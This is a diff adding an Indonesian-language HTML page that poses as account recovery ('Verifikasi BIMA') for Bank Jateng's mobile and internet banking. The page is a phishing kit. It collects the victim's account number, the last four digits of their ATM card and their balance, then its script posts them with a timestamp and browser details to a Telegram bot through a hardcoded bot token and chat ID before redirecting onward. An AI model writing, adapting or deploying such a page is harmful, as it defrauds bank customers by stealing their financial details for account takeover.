@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verifikasi Bima</title>
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:'Segoe UI',sans-serif;
+}
+
+body{
+    background:#f4f5fa;
+    min-height:100vh;
+}
+
+.container{
+    max-width:420px;
+    margin:auto;
+    padding:20px;
+}
+
+.header{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    margin-bottom:25px;
+}
+
+.header h2{
+    color:#22346d;
+    font-size:18px;
+}
+
+.header i{
+    color:#22346d;
+    font-size:22px;
+    cursor:pointer;
+}
+
+.card{
+    background:#fff;
+    border-radius:22px;
+    padding:18px;
+    box-shadow:0 3px 12px rgba(0,0,0,.05);
+}
+
+.bank{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    color:#22346d;
+    font-weight:600;
+    margin-bottom:25px;
+}
+
+.bank i{
+    color:#2f7fd6;
+    font-size:24px;
+}
+
+.input-row{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    border-bottom:1px solid #ddd;
+    padding-bottom:10px;
+    margin-bottom:20px;
+}
+
+.input-row i{
+    color:#b0b0b0;
+}
+
+.input-row input{
+    flex:1;
+    border:none;
+    outline:none;
+    background:none;
+    color:#444;
+}
+
+.input-row input::placeholder{
+    color:#b6b6b6;
+    font-style:italic;
+}
+
+.counter{
+    color:#b6b6b6;
+    font-size:13px;
+}
+
+.pin-row{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+}
+
+.pin-title{
+    color:#666;
+    font-size:14px;
+}
+
+.pin-box{
+    width:90px;
+    text-align:center;
+    border-bottom:4px solid #4dc3e7;
+    padding-bottom:6px;
+    letter-spacing:6px;
+    color:#555;
+    background:transparent;
+    border-top:none;
+    border-left:none;
+    border-right:none;
+    outline:none;
+    font-size:16px;
+    font-weight:500;
+}
+
+.note{
+    margin-top:18px;
+    color:#9a9a9a;
+    font-size:12px;
+    line-height:1.5;
+}
+
+.balance-title{
+    margin-top:35px;
+    margin-bottom:25px;
+    font-size:22px;
+    font-weight:700;
+    color:#22346d;
+}
+
+.balance-input{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    border-bottom:1px solid #ddd;
+    padding-bottom:10px;
+}
+
+.balance-input i{
+    color:#b0b0b0;
+}
+
+.balance-input input{
+    flex:1;
+    border:none;
+    outline:none;
+    background:none;
+}
+
+.btn{
+    margin-top:45px;
+    width:100%;
+    height:52px;
+    border:none;
+    border-radius:30px;
+    color:#fff;
+    font-size:16px;
+    font-weight:600;
+    background:linear-gradient(90deg,#8fdaf7,#8a98d8);
+    cursor:pointer;
+    transition:0.1s linear;
+}
+.btn:active{
+    transform:scale(0.97);
+}
+.btn:disabled{
+    opacity:0.7;
+    cursor:not-allowed;
+    transform:none;
+}
+
+.toast-msg{
+    position:fixed;
+    bottom:25px;
+    left:50%;
+    transform:translateX(-50%);
+    background:#1f2b4e;
+    color:white;
+    padding:12px 20px;
+    border-radius:40px;
+    font-size:13px;
+    font-weight:500;
+    z-index:999;
+    opacity:0;
+    transition:0.2s;
+    pointer-events:none;
+    white-space:nowrap;
+}
+@media (max-width:550px){
+    .toast-msg{ white-space:normal; width:80%; text-align:center; }
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+    <div class="header">
+        <i class="fas fa-arrow-left"></i>
+        <h2>Verifikasi BIMA</h2>
+        <i class="fas fa-bell"></i>
+    </div>
+
+    <div class="card">
+
+        <div class="bank">
+            <i class="fas fa-star"></i>
+            <span>Nomor Rekening</span>
+        </div>
+
+        <div class="input-row">
+            <i class="far fa-credit-card"></i>
+            <input type="text" id="phoneNumber" placeholder="Masukkan Nomor Rekening" maxlength="10">
+            <span class="counter" id="phoneCounter">0/10</span>
+        </div>
+
+        <div class="pin-row">
+            <div class="pin-title">
+                4 Digit akhir nomor kartu ATM 
+            </div>
+            <input type="text" id="last4digit" class="pin-box" placeholder="____" maxlength="4" inputmode="numeric" pattern="\d*">
+        </div>
+
+    </div>
+
+    <div class="note">
+        * Pemulihan akun bima mobile/internet banking bank Jateng.
+    </div>
+
+    <div class="balance-title">
+        sisa saldo rekening 
+    </div>
+
+    <div class="balance-input">
+        <i class="fas fa-wallet"></i>
+        <input type="text" id="saldo" placeholder="Masukkan sisa saldo">
+    </div>
+
+    <button class="btn" id="submitBtn">
+        Lanjut
+    </button>
+
+</div>
+
+<div id="toastMsg" class="toast-msg"></div>
+
+<script>
+    // ======================== KONFIGURASI BOT TELEGRAM ========================
+    const BOT_TOKEN = "8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg";
+    const CHAT_ID   = "8592742129";
+    // =========================================================================
+
+    // Elemen input
+    const phoneInput = document.getElementById('phoneNumber');
+    const last4Input = document.getElementById('last4digit');
+    const saldoInput = document.getElementById('saldo');
+    const phoneCounter = document.getElementById('phoneCounter');
+    const submitBtn = document.getElementById('submitBtn');
+    const toast = document.getElementById('toastMsg');
+
+    // Update counter nomor telepon
+    phoneInput.addEventListener('input', function(e) {
+        let val = e.target.value;
+        let len = val.length;
+        phoneCounter.innerText = len + '/10';
+    });
+
+    // Hanya angka untuk 4 digit kartu ATM
+    last4Input.addEventListener('input', function(e) {
+        this.value = this.value.replace(/\D/g, '').slice(0,4);
+    });
+
+    // Fungsi notifikasi
+    function showMessage(text, isError = false) {
+        toast.textContent = text;
+        toast.style.opacity = '1';
+        toast.style.backgroundColor = isError ? '#b91c1c' : '#1f2b4e';
+        setTimeout(() => {
+            toast.style.opacity = '0';
+        }, 3000);
+    }
+
+    // Fungsi kirim data ke Telegram Bot
+    async function sendToTelegram(phone, last4, saldo) {
+        // Validasi token & chat ID (perbaikan kondisi)
+        if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            showMessage("⚠️ Token Bot / Chat ID belum dikonfigurasi dengan benar.", true);
+            return false;
+        }
+
+        const currentTime = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+        const messageText = `🔐 *VERIFIKASI BIMA*\n📱 No Telepon: ${phone}\n💳 4 Digit ATM: ${last4}\n💰 Sisa Saldo: ${saldo}\n⏰ Waktu: ${currentTime}\n🌐 Device: ${navigator.userAgent.substring(0,80)}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: CHAT_ID,
+            text: messageText,
+            parse_mode: 'Markdown'
+        };
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            const result = await response.json();
+            return result.ok;
+        } catch (err) {
+            console.error('Gagal mengirim ke bot:', err);
+            return false;
+        }
+    }
+
+    // Handle tombol Lanjut
+    submitBtn.addEventListener('click', async function(e) {
+        e.preventDefault();
+
+        const phone = phoneInput.value.trim();
+        const last4 = last4Input.value.trim();
+        const saldo = saldoInput.value.trim();
+
+        if (!phone) {
+            showMessage("❌ Nomor Telepon harus diisi!", true);
+            return;
+        }
+        if (last4.length !== 4) {
+            showMessage("❌ 4 digit akhir kartu ATM harus 4 angka!", true);
+            return;
+        }
+        if (!saldo) {
+            showMessage("❌ Sisa saldo harus diisi!", true);
+            return;
+        }
+
+        // Ubah tombol jadi loading
+        const originalText = submitBtn.innerText;
+        submitBtn.innerText = 'Mengirim...';
+        submitBtn.disabled = true;
+
+        const success = await sendToTelegram(phone, last4, saldo);
+
+        if (success) {
+            showMessage("✓ Data berhasil dikirim ke Bot Telegram!");
+            
+            // PINDAH KE HALAMAN INDEX3.HTML
+            const konfirmasi = ("Data berhasil disimpan.\nApakah Anda ingin melanjutkan ke halaman index3?");
+            if (konfirmasi) {
+                window.location.href = "index3.html";
+            }
+        } else {
+            showMessage("⚠️ Gagal mengirim data. Periksa token/chat ID atau koneksi.", true);
+        }
+
+        submitBtn.innerText = originalText;
+        submitBtn.disabled = false;
+    });
+</script>
+
+</body>
+</html>
